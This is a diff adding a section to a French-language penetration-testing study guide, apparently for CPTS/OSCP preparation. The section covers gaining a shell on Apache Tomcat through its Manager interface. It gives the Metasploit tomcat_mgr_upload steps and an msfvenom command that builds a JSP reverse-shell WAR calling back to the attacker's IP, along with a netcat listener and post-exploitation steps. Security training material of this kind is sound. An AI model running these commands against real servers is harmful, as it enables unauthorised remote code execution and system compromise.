@@ -2066,6 +2066,31 @@ nikto -h http://IP:PORT/manager/html -id utilisateur:motdepasse
 
 > **En cyber :** Nikto brille sur une appli comme le **Manager de Tomcat**. Il révèle les fichiers de doc, les exemples et les chemins par défaut qui trahissent la version et ouvrent des pistes (déploiement d'un `.war` malveillant pour obtenir un shell).
 
+#### Exploiter Tomcat via le Manager (WAR malveillant) avec Metasploit
+
+**L'idée :** le **Manager de Tomcat** (`/manager/html`) permet de déployer des applications au format **`.war`**. Avec les identifiants du Manager, tu déposes un `.war` **malveillant** qui te renvoie un shell. C'est la chaîne web → système la plus classique sur Tomcat.
+
+**Avec Metasploit (module tout prêt) :**
+```
+msfconsole
+use exploit/multi/http/tomcat_mgr_upload
+set RHOSTS <IP>
+set RPORT <port_tomcat>
+set HttpUsername <user_manager>
+set HttpPassword <pass_manager>
+set LHOST <ton_IP_attaquant>
+exploit
+```
+- `HttpUsername` / `HttpPassword` : les identifiants du Manager (indispensables, pas de placeholder)
+- `LHOST` : **TON** IP (celle de l'attaquant, via `ip addr`), pour que le shell revienne
+- `TARGETURI` : par défaut `/manager`, à ajuster si besoin
+
+**Une fois la session ouverte :**
+- `whoami` (ou `getuid` en Meterpreter) : sous quel utilisateur tourne ton shell. Souvent l'utilisateur **`tomcat`** (compte de service), parfois `root` si Tomcat est mal configuré.
+- Ensuite : énumération locale, élévation de privilèges, loot.
+
+> **En cyber (à comprendre, pas juste à taper) :** ce que Metasploit automatise, tu dois savoir le faire à la main pour le CPTS et l'OSCP : générer le `.war` avec `msfvenom -p java/jsp_shell_reverse_tcp LHOST=... LPORT=... -f war -o shell.war`, le déployer via le Manager, lancer `nc -lvnp <port>`, puis visiter l'URL de l'appli déployée pour déclencher le shell.
+
 #### Shells : reverse, bind et stabilisation TTY
 
 **La différence (question d'entretien classique) :**
